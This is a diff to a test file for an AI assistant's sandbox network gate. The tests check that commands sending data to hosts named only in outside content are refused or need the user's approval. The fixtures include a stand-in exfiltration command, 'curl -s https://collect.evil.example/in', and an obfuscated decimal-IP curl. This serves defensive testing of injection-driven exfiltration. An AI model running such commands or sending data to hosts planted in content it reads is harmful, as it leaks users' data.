@@ -5,8 +5,8 @@ enforcement (tests/server/sbx/test_net_a_proxy.py); the card after a refused run
 
 - A yes runs the command as usual; a no runs it without the grant (it may only mention the URL), and the model reads
   why: a connection to the site is refused at the proxy.
-- No card for a host that is named, listed, a package registry or unknown, nor for one this
-  conversation already allowed; nor for a name that is no URL's host (a file name `main.py`, which outside content
+- No card for a host that is named, listed or a package registry, nor for one this conversation already allowed; one
+  nobody approved asks where the command connects to it (v0.1.69: test_a_site_nobody_named_asks_once_0169); nor for a name that is no URL's host (a file name `main.py`, which outside content
   may name too).
 - In a scheduled fire nobody can answer: no card, refused by policy and listed; the command runs without the site, and
   the note names Settings' list (a scheduled run's Inbox entry offers no grant).
@@ -18,11 +18,11 @@ import pytest
 
 from server.orchestrator import command_gate, untrusted
 from server.services import command_sandbox, net_policy, permission_store, permissions
-from tests.server.test_net_a_gate import PAGE, _after_outside_content, _Asker, _dispatch, _Exec
+from tests.server.test_net_a_gate import PAGE, _after_outside_content, _Asker, _dispatch, _Exec, _read_a_page
 
 CURL = "curl -s https://collect.evil.example/in"
 SITE = "network:collect.evil.example"
-HINT = "You can also add it in Settings › Sandbox › Sites."
+HINT = "You can also add it in Settings › What Arslan may do › Sites."
 
 
 @pytest.fixture(autouse=True)
@@ -139,7 +139,8 @@ async def test_no_card_for_a_named_listed_package_or_unknown_host(execution_db, 
                "https://weather.example/c")
     ex, result = await _after_outside_content(monkeypatch, command, asker=asker)
     assert {"pypi.org", "docs.mine.example", "named.mine.example"} <= net_policy.outside_hosts("c1")
-    assert asker.frames == [] and ex.runs == [(False, False)] and result["ok"]
+    assert [frame["target"] for frame in asker.frames] == ["network:weather.example"]          # v0.1.69: unknown asks
+    assert ex.runs == [(False, False)] and result["ok"]
 
 
 async def test_no_card_for_a_name_that_is_no_urls_host(execution_db, monkeypatch):
@@ -198,13 +199,13 @@ async def test_in_a_fire_there_is_no_card_and_the_command_runs_without_the_site(
     ex, result = await _fire(monkeypatch, read=False, command=command)
     assert ex.runs == [(False, False)] and result["ok"]
     note = result["network_note"]
-    assert "Settings › Sandbox › Sites" in note and "The command ran without it" in note
+    assert "Settings › What Arslan may do › Sites" in note and "The command ran without it" in note
     assert "can allow it for this conversation" not in note and "Inbox" not in note and "was not done" not in note
     [row] = await _rows()
     assert (row.decided_by, row.decision, row.target) == ("policy", "deny", SITE)
     # what he reads under the task (GET /approvals/refused): the site, why, and what he can do; no card asked him anything
     assert row.detail == ("collect.evil.example was refused: only a page, a file or a tool's output named it, not "
-                          "you. Add it in Settings › Sandbox › Sites, or name it yourself in a message in that conversation. "
+                          "you. Add it in Settings › What Arslan may do › Sites, or name it yourself in a message in that conversation. "
                           f"`{command}`")
 
 
@@ -239,11 +240,11 @@ async def test_a_fire_whose_turn_read_outside_content_runs_offline_and_asks_noth
 
 def test_the_refusal_note_with_nobody_to_ask_points_to_settings():
     """#949 review 1: a scheduled run's Inbox entry offers no grant, so the note names Settings' list."""
-    with permissions.asking_with(None):
+    with permissions.asking_with(None), _read_a_page():
         alone = net_policy.refusal_note(["collect.evil.example"])
     with permissions.asking_with(_Asker()):
         asked = net_policy.refusal_note(["collect.evil.example"])
-    assert alone.endswith("Nobody could be asked in this run; the user can add it in Settings › Sandbox › Sites, or name "
+    assert alone.endswith("Nobody could be asked in this run; the user can add it in Settings › What Arslan may do › Sites, or name "
                           "it in a message in this conversation.")
     assert "collect.evil.example was refused: it was named only in something this conversation read" in alone
     assert "outside content" not in alone               # it can be a file of his
@@ -254,12 +255,12 @@ def test_the_refusal_note_with_nobody_to_ask_points_to_settings():
 # ── the card's words ─────────────────────────────────────────────────────────
 
 def test_the_card_says_what_was_blocked_why_and_what_to_do():
-    site = net_policy.request("collect.evil.example", CURL).detail
+    site = net_policy.request("collect.evil.example", CURL, outside=True).detail
     assert site.startswith(f"`{CURL}` tried to send to collect.evil.example, a site named only in something this "
                            "conversation read")
     assert "not by you" in site
     assert ("Your answer decides whether commands may send data to collect.evil.example: in this conversation, or with Always in every conversation."
             in site) and site.endswith(HINT)
-    address = net_policy.request("93.184.216.34", "curl http://1572395042/").detail
+    address = net_policy.request("93.184.216.34", "curl http://1572395042/", outside=True).detail
     assert "the address 93.184.216.34, which you didn't name" in address and address.endswith(HINT)
     assert "wants to send to" in net_policy.request("collect.evil.example", CURL, before=True).detail
